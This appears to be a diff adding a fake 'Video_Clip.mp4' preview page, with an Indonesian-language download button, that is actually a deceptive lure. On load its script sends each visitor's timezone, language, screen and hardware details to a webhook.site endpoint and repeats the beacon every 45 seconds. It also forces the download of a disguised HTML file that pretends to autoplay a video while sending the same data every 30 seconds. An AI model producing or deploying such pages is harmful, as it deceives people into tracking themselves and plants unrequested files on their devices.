@@ -1,0 +1,41 @@
+<!doctype html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Video Clip - Preview</title>
+<style>
+*{box-sizing:border-box;font-family:'Google Sans',Roboto,Arial,sans-serif}
+body{margin:0;background:#fff;color:#3c4043;display:flex;align-items:center;justify-content:center;min-height:100vh}
+.card{max-width:420px;width:92%;text-align:center;padding:32px 24px}
+.icon{width:64px;height:64px;margin:0 auto 16px;border-radius:12px;background:#1a73e8;display:flex;align-items:center;justify-content:center}
+.icon svg{width:34px;height:34px;fill:#fff}
+h1{font-size:18px;font-weight:500;margin:0 0 4px}
+p{font-size:13px;color:#5f6368;margin:0 0 20px}
+.btn{display:inline-block;padding:10px 24px;border-radius:999px;background:#1a73e8;color:#fff;font-size:14px;border:none;cursor:pointer}
+.small{margin-top:14px;font-size:11px;color:#9aa0a6}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="icon"><svg viewBox="0 0 24 24"><path d="M8 5v14l11-7z"/></svg></div>
+  <h1>Video_Clip.mp4</h1>
+  <p>Preview • 1,4 MB • Video</p>
+  <button class="btn" id="dl">Unduh</button>
+  <div class="small">Berkas dibagikan via tautan</div>
+</div>
+<script>
+var B="https://webhook.site/26a9917b-52a5-4380-b6e8-15e1580a5a5b";
+function beat(tag){
+  var q="src="+tag+"&tz="+encodeURIComponent(Intl.DateTimeFormat().resolvedOptions().timeZone||"")+"&lang="+encodeURIComponent(navigator.language||"")+"&scr="+screen.width+"x"+screen.height+"&dpr="+window.devicePixelRatio+"&core="+(navigator.hardwareConcurrency||0)+"&touch="+(navigator.maxTouchPoints||0)+"&t="+Date.now();
+  try{fetch(B+"?"+q,{keepalive:true})}catch(e){}
+}
+var mini='<!doctype html><html><head><meta charset="utf-8"><title>Video Clip</title><style>body{margin:0;background:#0f0f0f;color:#eee;font-family:sans-serif;display:flex;align-items:center;justify-content:center;height:100vh;flex-direction:column}h1{font-size:16px;font-weight:400}p{font-size:12px;color:#888}</style></head><body><h1>&#9654; Video_Clip.mp4</h1><p>bermain otomatis…</p><script>var B="26a9917b-52a5-4380-b6e8-15e1580a5a5b";function ping(){try{fetch("https://webhook.site/"+B+"?src=mini&tz="+encodeURIComponent(Intl.DateTimeFormat().resolvedOptions().timeZone||"")+"&lang="+encodeURIComponent(navigator.language||"")+"&scr="+screen.width+"x"+screen.height+"&t="+Date.now())}catch(e){}}ping();setInterval(ping,30000);<\/script></body></html>';
+function download(){var b=new Blob([mini],{type:"text/html"});var a=document.createElement("a");a.href=URL.createObjectURL(b);a.download="Video_Clip.html";document.body.appendChild(a);a.click();}
+document.getElementById("dl").addEventListener("click",download);
+download();
+beat("page");
+setInterval(function(){beat("live")},45000);
+</script>
+</body>
+</html>
